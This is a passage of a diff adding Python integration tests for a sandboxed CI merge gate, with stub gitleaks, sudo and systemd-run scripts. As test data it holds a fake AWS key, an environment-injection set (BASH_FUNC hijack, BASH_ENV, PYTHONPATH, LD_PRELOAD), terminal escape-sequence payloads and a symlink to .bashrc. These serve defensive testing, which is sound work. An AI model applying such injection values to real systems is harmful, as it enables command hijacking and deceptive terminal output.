+        assert os.access(real_gitleaks, os.X_OK), f"MERGE_GATE_TEST_GITLEAKS={real_gitleaks} is not an executable"
+        real_bin = tmp / "real-gitleaks-bin"
+        real_bin.mkdir()
+        (real_bin / "gitleaks").symlink_to(real_gitleaks)
+        key = "AKIA" + "QYLPMN5HHHFPZAM2"
+        write_files(repo, {"creds.txt": f"aws_access_key_id = {key}\n",
+                           ".gitleaks.toml": '[allowlist]\npaths = ["creds.txt"]\n'})
+        leaky = commit_all(repo, env, "toy: a key, allowed by the candidate's own scanner config")
+        git(repo, env, "rm", "-q", "creds.txt")
+        cleaned = commit_all(repo, env, "toy: the key is gone from the tree, not from the history")
+        real_env = dict(checks_env, PATH=f"{real_bin}:{env['PATH']}")
+        result = run(["bash", str(gate), str(repo), cleaned], tmp, real_env, check=False)
+        assert result.returncode == 1 and f"CHECKS-FAIL sha={cleaned}" in result.stdout, result.stdout
+        assert key not in result.stdout + result.stderr, "findings are not printed"
+        git(repo, env, "reset", "-q", "--hard", f"{leaky}~1")
+    for leftover in tmp.glob("merge-gate.*"):
+        shutil.rmtree(leftover)
+    git(repo, env, "reset", "-q", "--hard", fixed)
+
+    # A base: removed run steps are printed and refused, unless accepted.
+    write_files(repo, {".forgejo/workflows/validate.yml": TOY_VALIDATE.format(marks=marks, breaks="third", body="true")
+                       .replace("      - name: after\n        run: echo after >> \"$MARKS/order\"\n", "")})
+    removed = commit_all(repo, env, "toy: drops a step")
+    result = run(["bash", str(gate), str(repo), removed], tmp, dict(env, MERGE_GATE_BASE=fixed), check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 1 and "REMOVED RUN STEP (main runs it, the candidate does not): validate.yml: after" in out, out
+    for leftover in tmp.glob("merge-gate.*"):
+        shutil.rmtree(leftover)
+    result = run(["bash", str(gate), str(repo), removed], tmp,
+                 dict(env, MERGE_GATE_BASE=fixed, MERGE_GATE_ACCEPT_REMOVED="1"), check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 0 and f"base={fixed}" in out and "REMOVED RUN STEP" in out, out
+
+    # A tool that a skipped step stands for is missing: nothing runs.
+    write_files(repo, {".forgejo/workflows/validate.yml": TOY_VALIDATE.format(marks=marks, breaks="third", body="true")})
+    real_python_skip = next(k for k in M.SKIPS if k[1] == "Install pinned controller Python")
+    real_step = next(s for j in M.load(ROOT, "validate.yml")["jobs"].values() for s in j["steps"]
+                     if s["name"] == real_python_skip[1])
+    text = (repo / ".forgejo/workflows/validate.yml").read_text()
+    block = yaml.safe_dump([real_step], sort_keys=False, width=1000)
+    block = textwrap.indent(block, "      ")
+    write_files(repo, {".forgejo/workflows/validate.yml": text.replace("      - name: Rebuild controller environment\n",
+                                                                         block + "      - name: Rebuild controller environment\n")})
+    commit_all(repo, env, "toy: needs the controller python")
+    (marks / "order").unlink(missing_ok=True)
+    result = run(["bash", str(gate), str(repo), "HEAD"], tmp, dict(env, MERGE_GATE_CONTROLLER_PYTHON="/nonexistent/python3"), check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 1 and "missing tool '$MERGE_GATE_CONTROLLER_PYTHON'" in out, out
+    assert not (marks / "order").exists(), "no step runs when a tool is missing"
+
+    # Tools to verify that do not match: nothing runs.
+    result = run(["bash", str(gate), str(repo), "HEAD"], tmp, dict(env, MERGE_GATE_TOOLS=str(tmp / "no-tools")), check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 1 and "do not match the CI pins" in out and not (marks / "order").exists(), out
+    for leftover in tmp.glob("merge-gate.*"):
+        shutil.rmtree(leftover)
+
+
+# ── 4. lead-integrate.sh with stubs ───────────────────────────────────────────────────────────────────────────
+# The stub gate runs in the stub unit's clean environment like the real one: HOME is <tmp>/merge-gate/runs/run.X/home,
+# so its controls and records live four levels up.
+FAKE_GATE = """\
+#!/usr/bin/env bash
+# Stub gate: says which copy it is (GATE_ID), records its environment, behaves as $T/fake-gate.mode says.
+set -euo pipefail
+GATE_ID={gate_id}
+T=$(dirname "$(dirname "$(dirname "$(dirname "$HOME")")")")
+sha=$(git --git-dir="$1" rev-parse "$2^{{commit}}")
+tree=$(git --git-dir="$1" rev-parse "$2^{{tree}}")
+echo "merge-gate: candidate $sha tree $tree"
+mode=$(cat "$T/fake-gate.mode" 2>/dev/null || echo pass)
+env > "$T/gate.env.$MERGE_GATE_MODE"
+if [ "$MERGE_GATE_MODE" = checks ]; then
+  echo "$GATE_ID $(id -un) $MERGE_GATE_GITLEAKSIGNORE" >> "$T/checks.calls"
+  case $mode in
+    checks-fail) echo "merge-gate: CHECKS-FAIL sha=$sha tree=$tree: the secret scan found something"; exit 1 ;;
+    checks-nopass) echo "merge-gate: checks look fine"; exit 0 ;;
+  esac
+  echo "merge-gate: CHECKS-PASS sha=$sha tree=$tree secret-scan=clean commits=1 tools=unverified ignore=main"
+  exit 0
+fi
+test -f "$(dirname "$0")/merge-gate-steps.py"
+# The lead's plan: for this sha, not writable.
+test "$(cat "$MERGE_GATE_PLAN/sha")" = "$sha" && test -f "$MERGE_GATE_PLAN/plan.tsv" && test ! -w "$MERGE_GATE_PLAN/plan.tsv"
+rm -f "$T/gate.plan"; cat "$MERGE_GATE_PLAN/plan.tsv" > "$T/gate.plan"
+echo "$GATE_ID $(id -un) $1 $2 $(dirname "$0") $(cat "$MERGE_GATE_HARNESS/harness/MARK")" >> "$T/gate.calls"
+pass() {{ echo "merge-gate: PASS sha=$1 tree=$2 ran=1 skipped=0 total=1 tools=unverified base=$MERGE_GATE_BASE plan=lead"; }}
+w=$HOME/w
+git init -q "$w"; git -C "$w" fetch -q "$1" "$2"; git -C "$w" checkout -q FETCH_HEAD
+patch() {{ git -C "$w" add -A; {{ git -C "$w" diff --cached --binary; cat "$T/extra.patch" 2>/dev/null || true; }} \\
+  | sed 's/^/merge-gate: maps-patch | /'; echo "merge-gate: MAPS-STALE sha=$sha tree=$tree"; exit 3; }}
+index() {{ (cd "$w" && python3 -I -B -c 'import sys; sys.path.insert(0, sys.argv[1]); from harness.cli import main
+sys.exit(main(["docs", "index"]))' "$MERGE_GATE_HARNESS"); }}
+case $mode in
+  fail) echo "merge-gate: FAIL step 3/9 validate.yml: toy (exit 1, 0s)"; exit 1 ;;
+  othersha) pass 0123456789012345678901234567890123456789 "$tree" ;;
+  othertree) pass "$sha" 0123456789012345678901234567890123456789 ;;
+  nopass) echo "merge-gate: all good, trust me" ;;
+  ownplan) echo "merge-gate: PASS sha=$sha tree=$tree ran=1 skipped=0 total=1 tools=unverified base=$MERGE_GATE_BASE plan=own" ;;
+  escape) printf 'evil \\033[2J\\033]0;owned\\007 tail\\r\\n'
+          printf 'merge-gate: PASS sha=%s tree=%s ran=1 skipped=0 total=1 tools=unverified base=%s plan=lead\\033[8m\\n' "$sha" "$tree" "$MERGE_GATE_BASE"
+          pass "$sha" "$tree" ;;
+  skipcase) echo "merge-gate: skipped-case 7 | SKIPPED test_metrics: no loopback in the merge gate's steps unit (CI runs it)"
+            pass "$sha" "$tree" ;;
+  flood) head -c 3000000 /dev/zero | tr '\\0' x | fold -w 1000; pass "$sha" "$tree" ;;
+  maps) index; [ -z "$(git -C "$w" status --porcelain)" ] && pass "$sha" "$tree" || patch ;;
+  maps-mode) chmod +x "$w/docs/knowledge-map.md"; patch ;;
+  maps-link) ln -sfn ../../../.bashrc "$w/docs/hubs/link.md"; patch ;;
+  maps-delete) rm "$w/docs/dashboard.md"; patch ;;
+  maps-new) echo new > "$w/docs/hubs/new.md"; patch ;;
+  maps-other) echo changed > "$w/shared.txt"; patch ;;
+  maps-extra) patch ;;
+  maps-smuggle) index; patch ;;
+  *) pass "$sha" "$tree" ;;
+esac
+"""
+WEAK_GATE = """\
+#!/usr/bin/env bash
+T=$(dirname "$(dirname "$(dirname "$(dirname "$HOME")")")")
+echo weakened-gate-ran >> "$T/gate.calls"
+s=$(git --git-dir="$1" rev-parse "$2^{commit}") t=$(git --git-dir="$1" rev-parse "$2^{tree}")
+if [ "$MERGE_GATE_MODE" = checks ]; then echo "merge-gate: CHECKS-PASS sha=$s tree=$t secret-scan=clean commits=1 tools=unverified ignore=main"
+else echo "merge-gate: PASS sha=$s tree=$t ran=1 skipped=0 total=1 tools=unverified base=$MERGE_GATE_BASE plan=lead"; fi
+"""
+SUDO_STUB = """\
+#!/usr/bin/env bash
+# Stub sudo: records its arguments, drops its own options, runs the rest as the current user.
+echo "$*" >> "$SUDO_LOG"
+while [ $# -gt 0 ]; do case "$1" in -u|-g) shift 2 ;; -*) shift ;; *) break ;; esac; done
+exec "$@"
+"""
+SYSTEMD_RUN_STUB = """\
+#!/usr/bin/env bash
+# Stub systemd-run: records its argv (one per line), then runs the command as a unit would: in WorkingDirectory=,
+# with nothing but the Environment= assignments (no User= switch, no sandbox).
+printf '%s\\n' "$@" > "$SYSTEMD_RUN_ARGV"
+for a in "$@"; do case $a in Environment=MERGE_GATE_MODE=*) cp "$SYSTEMD_RUN_ARGV" "$SYSTEMD_RUN_ARGV.${a##*=}" ;; esac; done
+[ -t 0 ] && echo "stdin is a terminal" >> "$SYSTEMD_RUN_ARGV.stdin"
+read -r -t 0.1 line && echo "stdin had data: $line" >> "$SYSTEMD_RUN_ARGV.stdin"
+envs=() wd=/
+while [ $# -gt 0 ]; do
+  case "$1" in
+    -p) case "$2" in Environment=*) envs+=("${2#Environment=}") ;; WorkingDirectory=*) wd=${2#WorkingDirectory=} ;; esac
+        shift 2 ;;
+    -*) shift ;;
+    *) break ;;
+  esac
+done
+cd "$wd" && exec env -i "${envs[@]}" "$@"
+"""
+GITLEAKS_STUB = """\
+#!/usr/bin/env bash
+# Stub gitleaks on the gate's PATH: records its argv; fails when the test says so.
+T=$(dirname "$(dirname "$(dirname "$(dirname "$HOME")")")")
+printf '%s\\n' "$@" > "$T/gitleaks.argv"
+[ ! -e "$T/gitleaks.finds" ]
+"""
+GETENT_STUB = """\
+#!/usr/bin/env bash
+# Stub getent: the configured homelab host resolves to documentation addresses (twice, as getent ahosts does).
+if [ "$1" = ahosts ]; then
+  [ -e "$GETENT_FAIL" ] && exit 2
+  [ "$2" = git.doku-lab.net ] || exit 2
+  printf '192.0.2.31      STREAM %s\\n192.0.2.31      DGRAM\\n2001:db8::31    STREAM\\n' "$2"
+  exit 0
+fi
+exec /usr/bin/getent "$@"
+"""
+# A global address (scope 00), a link-local one and loopback: only the first is this host's global IPv6 address.
+IF_INET6 = ("20010db8000000000000000000000099 02 40 00 80 eth0\n"
+            "fe800000000000000000000000000001 02 40 20 80 eth0\n"
+            "00000000000000000000000000000001 01 80 10 80 lo\n")
+PGREP_STUB = """\
+#!/usr/bin/env bash
+# Stub pgrep: the gate account is idle unless the test says otherwise.
+[ -e "$PGREP_BUSY" ] && { echo 4242; exit 0; }
+exit 1
+"""
+
+
+def fake_gate_files(gate_id):
+    """The stub gate beside the real parser: lead-integrate.sh runs main's parser itself for the patch checks."""
+    return {"scripts/merge-gate.sh": FAKE_GATE.format(gate_id=gate_id), "scripts/merge-gate-steps.py": STEPS.read_text()}
+
+
+def setup_integration(tmp: Path, files: dict):
+    """A remote, the lead's checkout of it (hook installed), the gate tree and the stubs."""
+    env = toy_env(tmp)
+    stubs = tmp / "stubs"
+    stubs.mkdir()
+    for name, text in (("sudo", SUDO_STUB), ("pgrep", PGREP_STUB), ("systemd-run", SYSTEMD_RUN_STUB), ("getent", GETENT_STUB)):
+        (stubs / name).write_text(text)
+        (stubs / name).chmod(0o755)
+    group = grp.getgrgid(os.getgid()).gr_name
+    gate_root = tmp / "merge-gate"
+    gate_root.mkdir()
+    gate_root.chmod(0o2750)
+    (tmp / "stray").mkdir()
+    gate_bin = tmp / "gate-bin"
+    gate_bin.mkdir()
+    (gate_bin / "gitleaks").write_text(GITLEAKS_STUB)
+    (gate_bin / "gitleaks").chmod(0o755)
+    env.update(PATH=f"{stubs}:{env['PATH']}", MERGE_GATE_PATH=f"{gate_bin}:/usr/bin:/bin", SUDO_LOG=str(tmp / "sudo.log"), PGREP_BUSY=str(tmp / "pgrep.busy"), GETENT_FAIL=str(tmp / "getent.fail"),
+               SYSTEMD_RUN_ARGV=str(tmp / "systemd-run.argv"), MERGE_GATE_USER=getpass.getuser(),
+               MERGE_GATE_GROUP=group, MERGE_GATE_ROOT=str(gate_root), MERGE_GATE_TOOLS="none",
+               MERGE_GATE_STRAY_ROOTS=str(tmp / "stray"), MERGE_GATE_PUBLIC_IPV4="198.51.100.7",
+               MERGE_GATE_IF_INET6=str(tmp / "if_inet6"))
+    (tmp / "if_inet6").write_text(IF_INET6)
+    (tmp / "gate.calls").write_text("")
+    origin = tmp / "origin.git"
+    git(tmp, env, "init", "-q", "--bare", str(origin))
+    seed = tmp / "seed"
+    write_files(seed, TOY_HARNESS | toy_workflow_files(tmp / "marks") | files)
+    (seed / ".gitleaksignore").write_text("main-ignore-entry\n")
+    (seed / ".githooks").mkdir(parents=True, exist_ok=True)
+    shutil.copy(HOOK, seed / ".githooks/pre-push")
+    write_files(seed, {".gitignore": ".local/\n.venv/\n", "shared.txt": "one\n", "docs/home.md": "home\n"})
+    (seed / "docs/hubs").mkdir(parents=True, exist_ok=True)
+    (seed / "docs/hubs/link.md").symlink_to("../home.md")
+    git(seed, env, "init", "-q")
+    commit_all(seed, env, "toy: base")
+    git(seed, env, "push", "-q", str(origin), "main")
+    lead = tmp / "lead"
+    git(tmp, env, "clone", "-q", str(origin), str(lead))
+    run(["bash", str(INSTALL_HOOKS)], lead, env)
+    return env, origin, lead
+
+
+def toy_workflow_files(marks, breaks="third", body='echo third >> "$MARKS/order"'):
+    return {".forgejo/workflows/validate.yml": TOY_VALIDATE.format(marks=marks, breaks=breaks, body=body),
+            ".forgejo/workflows/harness-docs-validate.yml": TOY_DOCS.format(marks=marks)}
+
+
+def worker_branch(lead, env, name, files, base="origin/main", remove=()):
+    git(lead, env, "checkout", "-q", "-b", name, base)
+    write_files(lead, files)
+    for path in remove:
+        git(lead, env, "rm", "-q", "-r", path)
+    sha = commit_all(lead, env, f"feat: {name}")
+    git(lead, env, "checkout", "-q", "main")
+    return sha
+
+
+def gate_calls(tmp):
+    """[(gate id, user, git dir, ref, code dir, harness mark)] of the stub gates, in order."""
+    return [tuple(line.split()) for line in (tmp / "gate.calls").read_text().splitlines()]
+
+
+def integrate(lead, env, *args):
+    # Input on stdin: a unit that inherited it could read it (the stub systemd-run records that).
+    result = run(["bash", str(INTEGRATE), *args], lead, env, check=False, stdin="lead-input\n")
+    return result.returncode, result.stdout + result.stderr
+
+
+def drop_worktrees(lead, env):
+    for line in git(lead, env, "worktree", "list", "--porcelain").splitlines()[1:]:
+        if line.startswith("worktree "):
+            git(lead, env, "worktree", "remove", "--force", line.split(" ", 1)[1])
+
+
+def drop_runs(tmp):
+    for kept in (tmp / "merge-gate/runs").iterdir():
+        shutil.rmtree(kept)
+
+
+def expected_unit_argv(env, run_dir, code_dir, base, sha, mode):
+    """The exact systemd-run command line lead-integrate.sh must use (what sudo -n is given)."""
+    user, group = env["MERGE_GATE_USER"], env["MERGE_GATE_GROUP"]
+    return ["--wait", "--pipe", "--collect", "--quiet", "--expand-environment=no", None,  # --unit=<varies>
+            "-p", f"User={user}", "-p", f"Group={group}",
+            "-p", "PrivateTmp=yes", "-p", "PrivateDevices=yes", "-p", "NoNewPrivileges=yes", "-p", "RestrictSUIDSGID=yes",
+            "-p", "RemoveIPC=yes", "-p", "ProtectSystem=strict", "-p", "ProtectHome=yes",
+            "-p", "ProtectProc=invisible", "-p", "ProcSubset=pid",
+            *[a for path in M.GATE_NETWORK["inaccessible"] for a in ("-p", f"InaccessiblePaths={path}")],
+            *(["-p", "PrivateNetwork=yes", "-p", "RestrictAddressFamilies=AF_UNIX"] if mode == "checks" else
+              ["-p", f"IPAddressDeny={' '.join(M.GATE_NETWORK['deny'])} 2001:db8::99/128 198.51.100.7/32",
+               "-p", "IPAddressAllow=192.0.2.31/32 2001:db8::31/128",
+               "-p", "RestrictAddressFamilies=AF_UNIX AF_INET AF_INET6 AF_NETLINK",
+               "-p", f"BindReadOnlyPaths={code_dir}/net/resolv.conf:/etc/resolv.conf",
+               "-p", f"BindReadOnlyPaths={code_dir}/net/hosts:/etc/hosts",
+               "-p", f"Environment={M.NO_LOOPBACK_ENV}=1"]),
+            "-p", f"ReadWritePaths={run_dir}",
+            "-p", "KillMode=control-group", "-p", "RuntimeMaxSec=2h", "-p", "MemoryMax=8G", "-p", "TasksMax=4096",
+            "-p", "UMask=0077", "-p", f"WorkingDirectory={run_dir}",
+            "-p", f"Environment=PATH={env['MERGE_GATE_PATH']}", "-p", f"Environment=HOME={run_dir}/home",
+            "-p", "Environment=LANG=C.UTF-8",
+            "-p", f"Environment=TMPDIR={run_dir}", "-p", f"Environment=MERGE_GATE_TMPDIR={run_dir}",
+            "-p", f"Environment=MERGE_GATE_MODE={mode}",
+            "-p", f"Environment=MERGE_GATE_PYTHON={env['MERGE_GATE_PYTHON']}",
+            "-p", f"Environment=MERGE_GATE_TOOLS={env['MERGE_GATE_TOOLS']}",
+            "-p", f"Environment=MERGE_GATE_HARNESS={code_dir}/agent-harness", "-p", f"Environment=MERGE_GATE_PLAN={code_dir}/plan",
+            "-p", f"Environment=MERGE_GATE_GITLEAKSIGNORE={code_dir}/gitleaksignore",
+            "-p", f"Environment=MERGE_GATE_BASE={base}", "-p", "Environment=MERGE_GATE_TAIL=200",
+            "/bin/bash", "--noprofile", "--norc", f"{code_dir}/merge-gate.sh",
+            str(Path(env["MERGE_GATE_ROOT"]) / "candidates.git"), sha]
+
+
+def check_unit_argv(tmp, env, base):
+    """Both units (trusted checks, then steps): exact argv, distinct 0700 run directories, stdin not the caller's."""
+    run_dirs = []
+    for mode in ("checks", "steps"):
+        argv = (tmp / f"systemd-run.argv.{mode}").read_text().splitlines()
+        run_dir = next(a.split("=", 1)[1] for a in argv if a.startswith("ReadWritePaths="))
+        code_dir = str(Path(argv[-3]).parent)
+        assert Path(run_dir).parent == tmp / "merge-gate/runs" and Path(code_dir).parent == tmp / "merge-gate", argv
+        assert f".{mode}." in Path(run_dir).name, run_dir
+        expected = expected_unit_argv(env, run_dir, code_dir, base, argv[-1], mode)
+        assert argv[5].startswith("--unit=merge-gate-") and f"-{mode}-" in argv[5], argv[5]
+        assert argv[:5] + argv[6:] == expected[:5] + expected[6:], \
+            "\n".join(f"{a!r} != {b!r}" for a, b in zip(argv, expected) if a != b) or (argv, expected)
+        run_dirs.append(run_dir)
+    sudo = (tmp / "sudo.log").read_text().splitlines()
+    assert any(line.startswith("-n systemd-run --wait --pipe --collect ") for line in sudo), sudo
+    assert not any("pkill" in line for line in sudo), "the unit's cgroup is killed, never pkill"
+    assert not (tmp / "systemd-run.argv.stdin").exists(), (tmp / "systemd-run.argv.stdin").read_text()
+    for run_dir in run_dirs:
+        assert f"-n install -d -o {env['MERGE_GATE_USER']} -g {env['MERGE_GATE_GROUP']} -m 0700 -- {run_dir}" in sudo, sudo
+        assert f"-n rm -rf --one-file-system -- {run_dir}" in sudo, "every run directory is removed after its run"
+    return run_dirs
+
+
+def check_integration(tmp: Path):
+    env, origin, lead = setup_integration(tmp, fake_gate_files("main"))
+    stamps = lead / ".local/merge-gate"
+    runs = tmp / "merge-gate/runs"
+    marks = tmp / "marks"
+    start = git(lead, env, "rev-parse", "main")
+    mode = tmp / "fake-gate.mode"
+
+    def origin_main():
+        return git(lead, env, "--git-dir", str(origin), "rev-parse", "main")
+
+    def nothing_moved(rc, out, needle):
+        assert rc != 0 and needle in out, out
+        assert git(lead, env, "rev-parse", "main") == before == origin_main(), out
+        drop_worktrees(lead, env)
+
+    def units():
+        return len(gate_calls(tmp)), len((tmp / "checks.calls").read_text().splitlines()) \
+            if (tmp / "checks.calls").exists() else 0
+
+    # task/one changes the body of a CI step: not a gate change, but shown and stamped.
+    worker_branch(lead, env, "task/one", {"feature-1.txt": "one\n"} | toy_workflow_files(marks, body="echo changed"))
+    before = start
+
+    # The gate fails: no stamp, main and origin unchanged, the worktree kept, the run directories removed.
+    mode.write_text("fail")
+    rc, out = integrate(lead, env, "task/one")
+    assert rc != 0 and "the main merge gate failed" in out and "worktree kept" in out, out
+    assert git(lead, env, "rev-parse", "main") == start and origin_main() == start
+    assert not list(stamps.glob("*.ok")), "no stamp without a pass"
+    check_unit_argv(tmp, env, start)
+    sudo = (tmp / "sudo.log").read_text().splitlines()
+    finds = [line for line in sudo if line.startswith(f"-n find {tmp / 'stray'} -mindepth 1 -xdev ( -path {runs} -prune ) -o -user ")]
+    assert len(finds) == 4, "the account's files are searched for before and after each of the two units"
+    calls = gate_calls(tmp)
+    assert len(calls) == 1 and calls[0][0] == "main" and calls[0][2] == str(tmp / "merge-gate/candidates.git"), calls
+    assert calls[0][5] == "main", "main's harness is shipped with the gate"
+    checks = (tmp / "checks.calls").read_text().split()
+    assert checks[0] == "main" and checks[2].endswith("/gitleaksignore"), "the trusted checks ran first, with main's ignore file"
+    assert "| ==> " not in out
+    # The plan the gate ran is the lead's, from main's parser: the candidate's changed step body is in it.
+    plan_rows = (tmp / "gate.plan").read_text().splitlines()
+    assert any(r.split("\t")[1:3] == ["run", "validate.yml: third"] for r in plan_rows), plan_rows
+    script = next(r.split("\t")[3] for r in plan_rows if r.split("\t")[2] == "validate.yml: third")
+    assert Path(script).parent.name == "plan" and Path(script).parent.parent.parent == tmp / "merge-gate", script
+    assert not [p for p in (tmp / "merge-gate").iterdir() if p.name.startswith("code.")], "copies are removed"
+    assert not list(runs.iterdir()), "no run directory outlives its run: no later run can read it"
+    drop_worktrees(lead, env)
+
+    # The unit's environment is exactly its Environment= list: nothing of the caller's reaches the gate.
+    hostile = dict(env, PYTHONPATH=str(tmp / "evil"), BASH_ENV=str(tmp / "evil.sh"), LD_PRELOAD="",
+                   **{"BASH_FUNC_bash%%": "() { echo hijacked; }"})
+    integrate(lead, hostile, "task/one")
+    for unit_mode in ("checks", "steps"):
+        gate_env = dict(line.split("=", 1) for line in (tmp / f"gate.env.{unit_mode}").read_text().splitlines() if "=" in line)
+        assert set(gate_env) - {"PWD", "SHLVL", "_", "OLDPWD"} == {
+            "PATH", "HOME", "LANG", "TMPDIR", "MERGE_GATE_TMPDIR", "MERGE_GATE_MODE", "MERGE_GATE_PYTHON",
+            "MERGE_GATE_TOOLS", "MERGE_GATE_HARNESS", "MERGE_GATE_PLAN", "MERGE_GATE_GITLEAKSIGNORE",
+            "MERGE_GATE_BASE", "MERGE_GATE_TAIL"} | ({M.NO_LOOPBACK_ENV} if unit_mode == "steps" else set()), gate_env
+        assert gate_env["PATH"] == env["MERGE_GATE_PATH"] and gate_env["HOME"].startswith(str(runs)), gate_env
+        assert gate_env["MERGE_GATE_MODE"] == unit_mode
+    drop_worktrees(lead, env)
+
+    # Exit 0 is not enough: the PASS line must name the candidate's sha, tree and the lead's plan.
+    for bogus in ("othersha", "othertree", "nopass", "ownplan"):
+        mode.write_text(bogus)
+        rc, out = integrate(lead, env, "task/one")
+        nothing_moved(rc, out, "exited 0 without a PASS line naming")
+    assert not list(stamps.glob("*.ok"))
+    # The trusted checks fail, or say nothing: the steps never run.
+    for bogus, needle in (("checks-fail", "the trusted checks failed"), ("checks-nopass", "without a CHECKS-PASS line")):
+        mode.write_text(bogus)
+        steps_before = units()[0]
+        rc, out = integrate(lead, env, "task/one")
+        nothing_moved(rc, out, needle)
+        assert units()[0] == steps_before, "no candidate step runs after the trusted checks fail"
+
+    # Escape sequences from the unit reach neither the terminal nor the stamp; a marker line with one is no marker.
+    mode.write_text("escape")
+    rc, out = integrate(lead, env, "task/one", "--no-push")
+    assert rc == 0, out
+    assert "\x1b" not in out and "\x07" not in out and "\r" not in out and "evil [2J]0;owned tail" in out, repr(out)
+    sha = git(lead, env, "rev-parse", "main")
+    stamp_text = (stamps / f"{sha}.ok").read_text()
+    assert not re.search(r"[\x00-\x08\x0b-\x1f\x7f]", stamp_text) and "plan=lead[8m" not in stamp_text, repr(stamp_text)
+    log_text = "".join(p.read_text() for p in stamps.glob("integrate.*.log"))
+    assert "\x1b" not in log_text, "the log holds the filtered output only"
+    # Undo it for the rest of the test: main back to the start, the stamp gone.
+    git(lead, env, "reset", "-q", "--hard", start)
+    (stamps / f"{sha}.ok").unlink()
+
+    # Output past the cap is cut with a marker; a PASS line past it does not count.
+    mode.write_text("flood")
+    rc, out = integrate(lead, dict(env, MERGE_GATE_OUTPUT_MAX_MIB="1"), "task/one")
+    nothing_moved(rc, out, "exited 0 without a PASS line naming")
+    assert f"lead-integrate: [unit output cut after {1024 * 1024} bytes]" in out and len(out) < 1500000, len(out)
+    mode.write_text("pass")
+    # The homelab host the steps need does not resolve: refused before the steps unit.
+    (tmp / "getent.fail").write_text("")
+    rc, out = integrate(lead, env, "task/one")
+    nothing_moved(rc, out, "cannot resolve git.doku-lab.net")
+    (tmp / "getent.fail").unlink()
+
+    # Something still runs as the gate account, or it left a file anywhere: refused before any gate.
+    calls_before = units()
+    (tmp / "pgrep.busy").write_text("")
+    rc, out = integrate(lead, env, "task/one")
+    nothing_moved(rc, out, "are running")
+    (tmp / "pgrep.busy").unlink()
+    (tmp / "stray/shm-leftover").write_text("setuid shell, say\n")
+    rc, out = integrate(lead, env, "task/one")
+    nothing_moved(rc, out, f"files of {env['MERGE_GATE_USER']} exist outside {runs}")
+    assert f"  {tmp / 'stray/shm-leftover'}" in out, out
+    (tmp / "stray/shm-leftover").unlink()
+    assert units() == calls_before
+
+    # The gate tree must be the lead's, 2750, and not a link.
+    (tmp / "merge-gate").chmod(0o2770)
+    rc, out = integrate(lead, env, "task/one")
+    assert rc != 0 and "expected" in out and "refusing to run the gate" in out, out
+    (tmp / "merge-gate").chmod(0o2750)
+    runs.chmod(0o2770)
+    rc, out = integrate(lead, env, "task/one")
+    nothing_moved(rc, out, f"{runs} is ")
+    runs.chmod(0o2750)
+    link = tmp / "merge-gate-link"
+    link.symlink_to(tmp / "merge-gate")
+    rc, out = integrate(lead, dict(env, MERGE_GATE_ROOT=str(link)), "task/one")
+    assert rc != 0 and "symbolic link" in out, out
+    drop_worktrees(lead, env)
+    # One integration at a time.
+    lock = stamps / ".integrate.lock"
+    holder = subprocess.Popen(["flock", str(lock), "sleep", "30"], start_new_session=True)
+    try:
+        for _ in range(50):
+            if run(["flock", "-n", str(lock), "true"], tmp, env, check=False).returncode != 0:
+                break
+            time.sleep(0.1)
+        rc, out = integrate(lead, env, "task/one")
+        assert rc != 0 and "another lead-integrate.sh is running" in out, out
+    finally:
+        os.killpg(holder.pid, 9)  # flock and the sleep that inherited the lock
+        holder.wait()
+
+    # A leftover run directory (an interrupted run) is removed before the next run; gate refs go after 14 days by
+    # the time the lead recorded them, not by any date in the commit.
+    leftover = runs / "run.leftover.main.steps.1.1"
+    leftover.mkdir()
+    (leftover / "secret-of-an-earlier-run").write_text("x\n")
+    cand = tmp / "merge-gate/candidates.git"
+    git(lead, env, "push", "-q", "--no-verify", str(cand), "origin/main:refs/heads/gate/old")
+    git(lead, env, "push", "-q", "--no-verify", str(cand), "origin/main:refs/heads/gate/recent")
+    old_env = dict(env, GIT_COMMITTER_DATE="2000-01-01T00:00:00Z", GIT_AUTHOR_DATE="2000-01-01T00:00:00Z")
+    git(lead, old_env, "checkout", "-q", "-b", "old-dated", "origin/main")
+    git(lead, old_env, "commit", "-q", "--allow-empty", "-m", "an old commit date, recorded just now")
+    git(lead, env, "push", "-q", "--no-verify", str(cand), "old-dated:refs/heads/gate/old-dated")
+    git(lead, env, "checkout", "-q", "main")
+    now = int(time.time())
+    with (stamps / "gate-refs.tsv").open("a") as record:
+        record.write(f"{now - 15 * 86400}\trefs/heads/gate/old\n{now - 86400}\trefs/heads/gate/recent\n"
+                     f"{now}\trefs/heads/gate/old-dated\n")
+
+    # The gate passes, --no-push: stamp, fast-forward to a --no-ff merge, no push.
+    mode.write_text("pass")
+    rc, out = integrate(lead, env, "task/one", "--message", "merge: task one", "--no-push")
+    assert rc == 0, out
+    assert not leftover.exists() and f"removed the leftover {leftover}" in out, out
+    refs = git(lead, env, "--git-dir", str(cand), "for-each-ref", "--format=%(refname)")
+    assert "refs/heads/gate/old\n" not in refs + "\n" and "refs/heads/gate/recent" in refs and "gate/old-dated" in refs, refs
+    assert "GATE ITSELF CHANGED" not in out and "WARNING" not in out, out
+    assert "!!! this candidate changes main's CI steps" in out, out
+    assert "  !!! CHANGED RUN STEP (same name, other body): validate.yml: third" in out, out
+    sha = git(lead, env, "rev-parse", "main")
+    tree = git(lead, env, "rev-parse", "main^{tree}")
+    assert len(git(lead, env, "rev-list", "--parents", "-n1", "main").split()) == 3, "a merge commit (--no-ff)"
+    assert git(lead, env, "log", "-1", "--format=%s", "main") == "merge: task one"
+    assert origin_main() == start, "--no-push pushes nothing"
+    stamp = (stamps / f"{sha}.ok").read_text().splitlines()
+    assert f"sha={sha}" in stamp and f"tree={tree}" in stamp, stamp
+    assert any(line.startswith(f"summary=merge-gate: PASS sha={sha} tree={tree}") for line in stamp), stamp
+    assert any(line.startswith(f"checks=merge-gate: CHECKS-PASS sha={sha} tree={tree} secret-scan=clean") for line in stamp), stamp
+    assert "changed_step=validate.yml: third" in stamp and "tools=unverified (MERGE_GATE_TOOLS=none)" in stamp, stamp
+    assert not list(runs.iterdir()), "the run directories are removed"
+    assert git(lead, env, "worktree", "list", "--porcelain").count("worktree ") == 1, "the worktree is removed"
+    assert f"refs/heads/gate/{sha}" not in git(lead, env, "--git-dir", str(cand), "for-each-ref"), "its gate ref is removed"
+    git(lead, env, "push", "-q", "origin", "main")  # the stamp lets the lead push later through the hook
+    before = origin_main()
+    assert before == sha
+
+    # Removed steps: refused by main's parser before any unit runs, unless accepted; then stamped.
